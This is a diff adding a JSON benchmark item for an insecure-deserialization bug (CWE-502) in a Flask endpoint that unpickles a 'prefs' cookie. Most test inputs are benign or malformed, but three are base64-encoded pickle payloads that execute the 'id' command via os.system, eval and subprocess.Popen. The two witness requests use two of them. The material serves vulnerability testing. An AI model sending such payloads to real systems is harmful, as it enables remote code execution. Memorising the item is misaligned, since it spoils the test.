@@ -1,0 +1,62 @@
+{
+ "id": "B010",
+ "kind": "bug",
+ "track": "python",
+ "class": {
+  "cwe": "CWE-502",
+  "level": 1,
+  "shape": "a cookie unpickled as it arrives"
+ },
+ "twin": "D010",
+ "entry": {
+  "kind": "flask"
+ },
+ "domain": {
+  "template": {
+   "requests": [
+    {
+     "path": "/prefs",
+     "cookies": {
+      "prefs": "@@c@@"
+     }
+    }
+   ]
+  },
+  "vars": {
+   "c": [
+    "",
+    "gASVEwAAAAAAAAB9lIwFdGhlbWWUjARkYXJrlHMu",
+    "gASVIAAAAAAAAAB9lCiMBXRoZW1llIwEZGFya5SMBGxhbmeUjAJmcpR1Lg==",
+    "gASVCwAAAAAAAABdlIwEZGFya5RhLg==",
+    "gASVDgAAAAAAAAB9lIwFdGhlbWWUSwNzLg==",
+    "!!!",
+    "gARnYXJiYWdl",
+    "Y29zCnN5c3RlbQooUydpZCcKdFIu",
+    "Y2J1aWx0aW5zCmV2YWwKKFMnX19pbXBvcnRfXygib3MiKS5zeXN0ZW0oImlkIiknCnRSLg==",
+    "Y3N1YnByb2Nlc3MKUG9wZW4KKChTJ2lkJwpsdFIu"
+   ]
+  }
+ },
+ "witnesses": [
+  {
+   "requests": [
+    {
+     "path": "/prefs",
+     "cookies": {
+      "prefs": "Y29zCnN5c3RlbQooUydpZCcKdFIu"
+     }
+    }
+   ]
+  },
+  {
+   "requests": [
+    {
+     "path": "/prefs",
+     "cookies": {
+      "prefs": "Y3N1YnByb2Nlc3MKUG9wZW4KKChTJ2lkJwpsdFIu"
+     }
+    }
+   ]
+  }
+ ]
+}
